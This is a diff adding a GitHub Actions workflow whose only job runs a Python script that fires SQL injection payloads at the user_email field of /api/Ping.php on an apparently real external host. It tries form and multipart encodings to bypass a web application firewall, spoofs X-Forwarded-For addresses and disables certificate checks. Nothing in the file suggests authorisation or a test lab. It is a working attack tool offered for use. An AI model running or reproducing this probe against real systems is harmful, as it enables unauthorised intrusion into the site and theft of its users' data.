@@ -1,0 +1,22 @@
+name: pingsqli
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 4
+    steps:
+      - name: Ping user_email SQLi and multipart WAF bypass
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,time
+          urllib3.disable_warnings(); A='https://wss.aipopo.click'; H={'User-Agent':'Mozilla/5.0'}
+          payloads=["' OR 1=1-- -","' OR '1'='1'-- -","' OR TRUE-- -","admin'-- -","' OR 1=1#","') OR ('1'='1'#","'||'1'='1'#","' OR 'x'='x'#","'/**/OR/**/1=1#","\\' OR 1=1-- -","' OR SLEEP(2)-- -","' OR IF(1=1,1,0)-- -"]
+          for i,p in enumerate(payloads):
+            base={'phone_id':f'20261228000001{i:02d}','phone_name':'sqli','android_version':'14','model':'sqli','install_date':'2026-12-28','user_email':p,'isonline':'0'}
+            for mode in ['form','multi']:
+              try:
+                if mode=='form': r=requests.post(A+'/api/Ping.php',data=base,headers={**H,'X-Forwarded-For':f'198.51.100.{i+40}'},timeout=12,verify=False)
+                else: r=requests.post(A+'/api/Ping.php',files={k:(None,v) for k,v in base.items()},headers={**H,'X-Forwarded-For':f'203.0.113.{i+40}'},timeout=12,verify=False)
+                print('PSQLI',i,mode,repr(p),r.status_code,len(r.content),repr(r.text[:500]),flush=True)
+              except Exception as e: print('PSQERR',i,mode,repr(e),flush=True)
+          PY
